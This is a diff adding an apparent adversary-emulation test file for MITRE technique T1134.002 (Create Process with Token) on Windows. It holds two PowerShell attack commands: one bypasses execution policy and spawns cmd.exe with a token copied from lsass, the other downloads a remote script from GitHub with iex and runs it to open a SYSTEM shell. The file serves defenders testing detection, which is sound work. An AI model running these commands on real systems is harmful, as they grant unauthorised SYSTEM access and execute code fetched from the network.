@@ -1,0 +1,31 @@
+technique_id: T1134.002
+name: Create Process with Token
+platform: windows
+tests:
+- name: Access Token Manipulation
+  description: "This Action demonstrates how an access token for a specific program\
+    \ can spawn another program under a different owner. \nAdversaries can leverage\
+    \ access tokens to run programs under a different user not only to achieve privilege\
+    \ escalation but also to evade detection by blending in with normal user activity.\
+    \ \nThis Action will query all processes and list the process name and owner.It\
+    \ will then make a copy of an existing token to create a new instance of cmd.exe"
+  command: 'Set-ExecutionPolicy -Scope Process Bypass -Force
+
+    $owners = @{}
+
+    gwmi win32_process |% {$owners[$_.handle] = $_.getowner().user}
+
+    Get-Process | Select ProcessName,Id,@{l="Owner";e={$owners[$_.id.tostring()]}}
+
+    & "$PathToAtomicsFolder\T1134.002\src\GetToken.ps1"; [MyProcess]::CreateProcessFromParent((Get-Process
+    lsass).Id,"cmd.exe")
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Get SYSTEM shell - Pop System Shell using Token Manipulation technique
+  description: Get SYSTEM shell - Pop System Shell using Token Manipulation technique
+    via function of WinPwn
+  command: iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/TokenManipulation/Get-WinlogonTokenSystem.ps1');Get-WinLogonTokenSystem
+  cleanup: ''
+  input_arguments: {}
